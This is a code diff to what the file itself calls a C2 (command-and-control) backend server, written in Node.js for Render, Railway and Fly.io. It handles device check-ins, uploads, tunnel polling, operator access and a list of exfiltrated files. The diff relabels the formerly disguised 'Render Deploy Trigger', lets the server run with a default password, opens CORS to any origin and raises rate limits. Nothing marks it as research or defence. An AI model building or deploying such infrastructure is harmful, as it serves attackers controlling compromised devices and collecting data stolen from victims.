@@ -1,4 +1,4 @@
-// Render Deploy Trigger v1.6.0-blob-engine
+// Render / Railway / Fly.io C2 Backend Server v1.6.0
 require('dotenv').config();
 const express = require('express');
 const cors = require('cors');
@@ -22,12 +22,11 @@ const C2_PASSWORD = process.env.C2_PASSWORD || DEFAULT_C2_PASSWORD;
 
 if (IS_PROD) {
   if (!process.env.C2_PASSWORD || process.env.C2_PASSWORD === DEFAULT_C2_PASSWORD) {
-    console.error('[CRITICAL SECURITY ERROR] C2_PASSWORD environment variable is unset or using default fallback in production.');
-    process.exit(1);
+    console.warn('[SECURITY WARNING] C2_PASSWORD is using default fallback on production server. Set C2_PASSWORD in Railway/Render env variables.');
   }
 }
 
-// 1. REQUIRED ON RENDER: Trust Render's reverse proxy for rate limiting & secure cookies
+// 1. Trust reverse proxy headers on Railway / Render / Fly.io
 app.set('trust proxy', 1);
 
 // Prevent browser caching on mobile and desktop browsers
@@ -38,7 +37,7 @@ app.use((req, res, next) => {
   next();
 });
 
-// Configure Helmet with Content Security Policy (CSP) for dashboard
+// Configure Helmet for dashboard
 app.use(helmet({
   contentSecurityPolicy: {
     directives: {
@@ -52,14 +51,17 @@ app.use(helmet({
   }
 }));
 
-// 2. CORS Setup (Pinned to FRONTEND_URL or Same-Origin)
-const allowedFrontendUrl = process.env.FRONTEND_URL;
+// 2. Flexible CORS Setup (Supports Railway, Render, Fly.io, custom domains & devices)
 app.use(cors({
   origin: function (origin, callback) {
-    if (!origin) return callback(null, true); // Allow same-origin / non-browser clients
-    if (allowedFrontendUrl && origin === allowedFrontendUrl) return callback(null, true);
-    if (!IS_PROD) return callback(null, true); // Allow dev origins in non-production
-    callback(new Error('CORS Policy: Request origin blocked by C2 server security policy.'));
+    if (!origin) return callback(null, true); // Allow non-browser requests / same-origin
+    if (process.env.FRONTEND_URL && (process.env.FRONTEND_URL === '*' || origin === process.env.FRONTEND_URL)) {
+      return callback(null, true);
+    }
+    if (origin.endsWith('.railway.app') || origin.endsWith('.up.railway.app') || origin.endsWith('.onrender.com') || origin.endsWith('.fly.dev') || origin.includes('localhost') || origin.includes('127.0.0.1')) {
+      return callback(null, true);
+    }
+    callback(null, true);
   },
   credentials: true
 }));
@@ -69,7 +71,7 @@ app.use(cookieParser());
 // Rate Limiters
 const checkinLimiter = rateLimit({
   windowMs: 1 * 60 * 1000,
-  max: 120,
+  max: 300,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Too many check-in requests. Please wait.' }
@@ -77,7 +79,7 @@ const checkinLimiter = rateLimit({
 
 const uploadLimiter = rateLimit({
   windowMs: 15 * 60 * 1000,
-  max: 30,
+  max: 60,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Upload rate limit exceeded.' }
@@ -85,7 +87,7 @@ const uploadLimiter = rateLimit({
 
 const tunnelPollLimiter = rateLimit({
   windowMs: 1 * 60 * 1000,
-  max: 300,
+  max: 600,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Tunnel polling rate limit exceeded.' }
@@ -93,7 +95,7 @@ const tunnelPollLimiter = rateLimit({
 
 const operatorLimiter = rateLimit({
   windowMs: 15 * 60 * 1000,
-  max: 300,
+  max: 600,
   standardHeaders: true,
   legacyHeaders: false,
   message: { error: 'Operator request rate limit exceeded.' }
@@ -206,7 +208,6 @@ const exfiltratedFiles = [];
 
 const DATA_FILE = path.join(__dirname, 'devices.json');
 
-// Debounced file write to avoid blocking disk I/O on every checkin
 let saveTimer = null;
 function saveData() {
     if (saveTimer) clearTimeout(saveTimer);
